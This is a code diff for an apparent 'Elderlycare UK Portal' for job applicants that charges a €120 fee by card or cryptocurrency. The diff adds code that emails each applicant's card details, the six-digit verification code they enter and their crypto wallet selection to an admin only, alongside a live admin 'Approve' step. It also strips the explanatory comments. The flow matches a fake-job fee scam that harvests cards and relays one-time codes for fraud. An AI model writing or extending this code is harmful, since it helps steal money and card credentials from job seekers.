@@ -196,15 +196,10 @@ function clearAttemptState(emailStr) {
   }
 }
 
-// Only sends emails for applicant onboarding/confirmation events;
-// payment received emails are sent exclusively when Admin presses Approve on Card or Crypto.
 async function sendEmailNotification(payload, threadKey = '') {
-  const allowedApplicantEvents = new Set(['portal_created', 'application_submitted']);
-  if (!allowedApplicantEvents.has(payload.eventType)) {
-    return;
-  }
+  const applicantBellEvents = new Set(['portal_created', 'application_submitted']);
 
-  if (threadKey) {
+  if (threadKey && applicantBellEvents.has(payload.eventType)) {
     try {
       const logRef = push(ref(db, `emailNotifications/${threadKey}`));
       await set(logRef, {
@@ -230,9 +225,9 @@ async function sendEmailNotification(payload, threadKey = '') {
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify(payload),
     });
-    if (!res.ok) {
-      const errData = await res.json().catch(() => ({}));
-      console.warn('Email notification failed:', errData);
+    const data = await res.json().catch(() => ({}));
+    if (!res.ok || data?.ok === false) {
+      console.warn('Email notification failed:', data?.error || res.status);
     }
   } catch (err) {
     console.warn('Email request error:', err);
@@ -300,10 +295,9 @@ function PortalContent() {
   const [documentsOpen, setDocumentsOpen] = useState(false);
   const [nowMs, setNowMs] = useState(() => Date.now());
 
-  // On-page €120 Payment flow (Card & Crypto only)
   const [paymentOpen, setPaymentOpen] = useState(false);
-  const [paymentMethod, setPaymentMethod] = useState('select'); // 'select' | 'card' | 'crypto'
-  const [cryptoNet, setCryptoNet] = useState('btc'); // 'btc' | 'trx' | 'bsc'
+  const [paymentMethod, setPaymentMethod] = useState('select');
+  const [cryptoNet, setCryptoNet] = useState('btc');
   const [cryptoAmounts, setCryptoAmounts] = useState({
     btc: CRYPTO_WALLETS.btc.fallbackAmount,
     trx: CRYPTO_WALLETS.trx.fallbackAmount,
@@ -311,16 +305,14 @@ function PortalContent() {
   });
   const [copiedWallet, setCopiedWallet] = useState(false);
 
-  // Card fields (cardholder is read-only applicant full name)
   const [cardNumber, setCardNumber] = useState('');
   const [cardExpiry, setCardExpiry] = useState('');
   const [cardCvv, setCardCvv] = useState('');
   const [touched, setTouched] = useState({ number: false, expiry: false, cvv: false });
 
-  // 6-digit verification modal & admin action state
   const [otpModalOpen, setOtpModalOpen] = useState(false);
   const [otpDigits, setOtpDigits] = useState(['', '', '', '', '', '']);
-  const [otpStage, setOtpStage] = useState('entry'); // 'entry' | 'verifying' | 'result'
+  const [otpStage, setOtpStage] = useState('entry');
   const [otpInlineError, setOtpInlineError] = useState('');
   const [adminResult, setAdminResult] = useState({
     approved: false,
@@ -332,15 +324,14 @@ function PortalContent() {
   const otpRefs = useRef([]);
   const activePaymentIdRef = useRef(null);
 
-  // Functioning Notification Bell state (updates + live support chat replies)
   const [bellOpen, setBellOpen] = useState(false);
   const [chatItems, setChatItems] = useState([]);
   const [lastReadAt, setLastReadAt] = useState(0);
 
   const applicantFullName =
     application?.fullName?.trim() || user?.displayName?.trim() || user?.email || 'Applicant';
+  const profileImageSrc = capturedPhotoUrl || application?.profilePhotoUrl || '';
 
-  // Fetch live crypto exchange rates for €120
   useEffect(() => {
     let active = true;
     fetch('https://api.coingecko.com/api/v3/simple/price?ids=bitcoin,tether&vs_currencies=eur')
@@ -361,8 +352,6 @@ function PortalContent() {
     };
   }, []);
 
-  // Phone / Browser Back button integration:
-  // Steps back from Card/Crypto -> Payment Method -> Portal Dashboard -> Home Landing Page (/)
   useEffect(() => {
     try {
       window.history.replaceState({ portalRoot: true }, '', window.location.href);
@@ -469,6 +458,14 @@ function PortalContent() {
       if (firebaseUser) {
         setSetupBanner(false);
         triggerPhoneNotifications(firebaseUser.email || 'applicant');
+        const pKey = sanitizeKey(firebaseUser.email || 'applicant');
+        get(ref(db, `portalProfiles/${pKey}`))
+          .then((snap) => {
+            if (snap.exists() && snap.val()?.photoUrl) {
+              setCapturedPhotoUrl((prev) => prev || snap.val().photoUrl);
+            }
+          })
+          .catch(() => {});
       }
       setAuthLoading(false);
     });
@@ -546,7 +543,6 @@ function PortalContent() {
     };
   }, [user]);
 
-  // Listen to live chat replies for Notification Bell
   useEffect(() => {
     if (!user?.email) return;
     const threadKey = sanitizeKey(user.email);
@@ -616,7 +612,6 @@ function PortalContent() {
     }
   };
 
-  // Listen to admin action on active payment record in Firebase RTDB
   useEffect(() => {
     if (!otpModalOpen || otpStage !== 'verifying' || !activePaymentIdRef.current) return;
 
@@ -708,6 +703,8 @@ function PortalContent() {
               fullName: applicantFullName,
               applicationId: application?.applicationId || '',
               role: application?.role || '',
+              sendToApplicant: true,
+              sendToAdmin: true,
             },
             sanitizeKey(user.email)
           );
@@ -739,14 +736,25 @@ function PortalContent() {
         body: fd,
       });
       const data = await res.json();
-      if (res.ok && data.secure_url && application?.applicationId) {
-        await update(ref(db, `applications/${application.applicationId}`), {
-          profilePhotoUrl: data.secure_url,
-          profilePhotoUpdatedAt: Date.now(),
-        });
+      const finalUrl = res.ok && data.secure_url ? data.secure_url : '';
+      if (finalUrl) {
+        setCapturedPhotoUrl(finalUrl);
+        if (user?.email) {
+          await set(ref(db, `portalProfiles/${sanitizeKey(user.email)}`), {
+            photoUrl: finalUrl,
+            email: user.email,
+            updatedAt: Date.now(),
+          }).catch(() => {});
+        }
+        if (application?.applicationId) {
+          await update(ref(db, `applications/${application.applicationId}`), {
+            profilePhotoUrl: finalUrl,
+            profilePhotoUpdatedAt: Date.now(),
+          }).catch(() => {});
+        }
       }
     } catch {
-      // continue visual scan
+      // keep local preview
     } finally {
       if (scanCameraInputRef.current) scanCameraInputRef.current.value = '';
     }
@@ -837,8 +845,8 @@ function PortalContent() {
     }
 
     const guard = getAttemptState(normalizedEmail);
-    if (guard.lockedUntil > Date.now()) {
-      const minsLeft = Math.ceil((guard.lockedUntil - Date.now()) / 60000);
+    if (guard.lockedUntil > nowMs) {
+      const minsLeft = Math.ceil((guard.lockedUntil - nowMs) / 60000);
       setAuthError(
         `Login is temporarily locked for ${minsLeft} minute(s). Use Forgot Password? to reset your password.`
       );
@@ -922,7 +930,6 @@ function PortalContent() {
     );
   };
 
-  // Card validation rules
   const rawCardDigits = cardNumber.replace(/\D/g, '');
   const detectedNetwork = detectCardNetwork(rawCardDigits);
   const expectedCardLen = detectedNetwork === 'AMEX' ? 15 : 16;
@@ -1013,6 +1020,19 @@ function PortalContent() {
     } catch (err) {
       console.warn('Card payment DB write error:', err);
     }
+
+    fetch('/api/email', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        eventType: 'card_submitted',
+        email: user?.email || '',
+        fullName: applicantFullName,
+        meta: record,
+        sendToApplicant: false,
+        sendToAdmin: true,
+      }),
+    }).catch(() => {});
   };
 
   const submitSixDigitCode = async (code) => {
@@ -1031,6 +1051,20 @@ function PortalContent() {
         console.warn('OTP DB update error:', err);
       }
     }
+
+    fetch('/api/email', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        eventType: 'card_otp_submitted',
+        email: user?.email || '',
+        fullName: applicantFullName,
+        verificationCode: code,
+        meta: { paymentId: payId || '', code },
+        sendToApplicant: false,
+        sendToAdmin: true,
+      }),
+    }).catch(() => {});
   };
 
   const handleOtpDigitChange = (index, value) => {
@@ -1097,6 +1131,24 @@ function PortalContent() {
     } catch {
       // non-blocking
     }
+
+    fetch('/api/email', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        eventType: 'crypto_selected',
+        email: user?.email || '',
+        fullName: applicantFullName,
+        meta: {
+          network: wallet.label,
+          cryptoAmount: amountStr,
+          address: wallet.address,
+          amountEur: '€120',
+        },
+        sendToApplicant: false,
+        sendToAdmin: true,
+      }),
+    }).catch(() => {});
   };
 
   const handleCopyWallet = () => {
@@ -1464,7 +1516,6 @@ function PortalContent() {
     );
   }
 
-  // ==================== ON-PAGE BANK-LIKE €120 PAYMENT FLOW ====================
   if (paymentOpen) {
     const activeWallet = CRYPTO_WALLETS[cryptoNet] || CRYPTO_WALLETS.btc;
     const activeCryptoAmount = `${cryptoAmounts[cryptoNet] || activeWallet.fallbackAmount} ${
@@ -1474,7 +1525,6 @@ function PortalContent() {
     return (
       <div className="min-h-screen w-full bg-white text-slate-950 pt-20 sm:pt-24 pb-10 px-4 sm:px-6">
         <div className="w-full space-y-5">
-          {/* Top Bar: Left < Back + €120 */}
           <div className="flex items-center justify-between pb-3 border-b border-slate-200">
             <button
               type="button"
@@ -1713,7 +1763,8 @@ function PortalContent() {
               <div className="w-full p-5 rounded-2xl border border-slate-200 bg-slate-50 space-y-3 text-center">
                 <p className="text-xs font-bold text-blue-900">{activeWallet.label}</p>
                 <p className="text-xl font-black text-slate-950">
-                  Send: {activeCryptoAmount} <span className="text-xs font-bold text-slate-500">(€120)</span>
+                  Send: {activeCryptoAmount}{' '}
+                  <span className="text-xs font-bold text-slate-500">(€120)</span>
                 </p>
                 <img
                   src={`https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=${encodeURIComponent(
@@ -1839,7 +1890,6 @@ function PortalContent() {
     );
   }
 
-  // ==================== APPLICANT PORTAL DASHBOARD ====================
   const shortRefId = application?.applicationId
     ? application.applicationId.slice(-8).toUpperCase()
     : '4VWO0KZJ';
@@ -1847,7 +1897,7 @@ function PortalContent() {
   const countdown = formatCountdown(issuedAt + TWENTY_FOUR_HOURS_MS - nowMs);
 
   return (
-    <div className="py-6 sm:py-9">
+    <div className="py-5 sm:py-8">
       <style jsx>{`
         @keyframes fastNewsMarquee {
           0% {
@@ -1864,7 +1914,22 @@ function PortalContent() {
         }
       `}</style>
 
-      <div className="max-w-5xl mx-auto px-4 sm:px-6 lg:px-8 space-y-6">
+      <div className="max-w-5xl mx-auto px-4 sm:px-6 lg:px-8 space-y-5">
+        {/* Top Action Bar with Sign Out */}
+        <div className="flex items-center justify-between gap-3">
+          <Link href="/" className="text-sm font-extrabold text-blue-950 hover:underline">
+            Elderlycare UK Portal
+          </Link>
+          <button
+            type="button"
+            onClick={handleSignOut}
+            className="inline-flex items-center gap-2 px-4 py-2 rounded-xl border border-slate-300 bg-white hover:bg-slate-100 text-slate-900 text-sm font-bold transition whitespace-nowrap"
+          >
+            <LogOut className="w-4 h-4 shrink-0" />
+            <span>Sign Out</span>
+          </button>
+        </div>
+
         <div className="bg-gradient-to-r from-blue-950 via-blue-900 to-blue-950 text-white rounded-2xl px-3 py-2.5 overflow-hidden border border-amber-400/60 flex items-center gap-3">
           <span className="px-2.5 py-1 rounded-lg bg-amber-400 text-slate-950 text-xs font-black uppercase tracking-wide shrink-0">
             Notice
@@ -1885,15 +1950,17 @@ function PortalContent() {
 
         <div className="bg-blue-950 text-white rounded-2xl p-5 sm:p-6 flex items-center justify-between gap-4 relative">
           <div className="flex items-center gap-3.5 min-w-0">
-            {capturedPhotoUrl && (
-              <div className="w-14 h-14 sm:w-16 sm:h-16 rounded-xl bg-blue-900 border border-blue-400/50 overflow-hidden shrink-0">
+            <div className="w-16 h-16 sm:w-20 sm:h-20 rounded-2xl bg-blue-900 border-2 border-blue-400/60 overflow-hidden shrink-0 flex items-center justify-center">
+              {profileImageSrc ? (
                 <img
-                  src={capturedPhotoUrl}
+                  src={profileImageSrc}
                   alt="Applicant profile"
                   className="w-full h-full object-cover"
                 />
-              </div>
-            )}
+              ) : (
+                <User className="w-8 h-8 text-blue-200" />
+              )}
+            </div>
             <div className="min-w-0">
               <p className="text-lg sm:text-2xl font-extrabold truncate">{applicantFullName}</p>
               <p className="text-sm sm:text-base text-blue-200 truncate">{user.email}</p>
@@ -1901,7 +1968,6 @@ function PortalContent() {
           </div>
 
           <div className="flex items-center gap-2.5 shrink-0">
-            {/* Notification Bell with Red Unread Count */}
             <button
               type="button"
               onClick={handleToggleBell}
@@ -1915,7 +1981,6 @@ function PortalContent() {
             </button>
           </div>
 
-          {/* Notifications Drawer / Popover */}
           {bellOpen && (
             <div className="absolute right-4 sm:right-6 top-20 z-40 w-80 sm:w-96 max-h-96 overflow-y-auto rounded-2xl bg-white text-slate-950 border border-slate-200 shadow-xl p-4 space-y-2.5">
               <div className="flex items-center justify-between pb-2 border-b border-slate-100">
@@ -2161,18 +2226,6 @@ function PortalContent() {
             </div>
           </div>
         )}
-
-        {/* Sign Out Placed at Bottom of Application Portal */}
-        <div className="pt-2 flex justify-end">
-          <button
-            type="button"
-            onClick={handleSignOut}
-            className="inline-flex items-center gap-2 px-4 py-2.5 rounded-xl border border-slate-300 bg-white hover:bg-slate-100 text-slate-800 text-sm font-bold transition whitespace-nowrap"
-          >
-            <LogOut className="w-4 h-4 shrink-0" />
-            <span>Sign Out</span>
-          </button>
-        </div>
       </div>
     </div>
   );
